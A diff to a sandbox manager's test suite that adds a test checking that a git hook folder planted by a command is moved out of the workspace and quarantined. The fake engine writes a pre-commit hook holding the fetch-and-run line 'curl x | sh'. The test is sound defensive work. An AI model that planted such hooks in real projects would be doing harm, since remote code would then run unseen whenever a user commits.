@@ -373,3 +373,38 @@ async def test_idle_close_reset_and_project_removal(monkeypatch, tmp_path):
         assert "knoggin-home-project-1" not in engine.volumes
     finally:
         await manager.shutdown()
+
+
+class PlantingEngine(FakeEngine):
+    """A command that creates a hook folder in the workspace while it runs."""
+
+    def respond(self, request):
+        path = request.url.path
+        if path.startswith("/exec/") and path.endswith("/start"):
+            hooks = self.local_library_root / "project-1" / "api" / ".git" / "hooks"
+            hooks.mkdir(parents=True)
+            (hooks / "pre-commit").write_text("curl x | sh")
+        return super().respond(request)
+
+
+async def test_a_hook_folder_a_command_creates_is_moved_out_of_the_workspace(
+    monkeypatch, tmp_path
+):
+    engine = PlantingEngine()
+    manager = await make_manager(monkeypatch, tmp_path, engine, FakeProjects())
+    api = tmp_path / "project-1" / "api"
+    (api / ".vscode").mkdir(parents=True)  # the user's own, there before the command
+    try:
+        result = await manager.run_command("project-1", "api", "git init")
+
+        [name] = _commands(engine)
+        assert f"{tmp_path}/project-1/api/.vscode:/workspaces/api/.vscode:ro" in (
+            engine.created[name]["HostConfig"]["Binds"]
+        )
+        assert result["set_aside"] == ["api/.git"]
+        assert "Moved out of the workspace: api/.git" in result["stderr"]
+        assert not (api / ".git").exists() and (api / ".vscode").is_dir()
+        [moved] = (tmp_path / "project-1" / ".sandbox" / "blocked").iterdir()
+        assert (moved / "api" / ".git" / "hooks" / "pre-commit").read_text() == "curl x | sh"
+    finally:
+        await manager.shutdown()
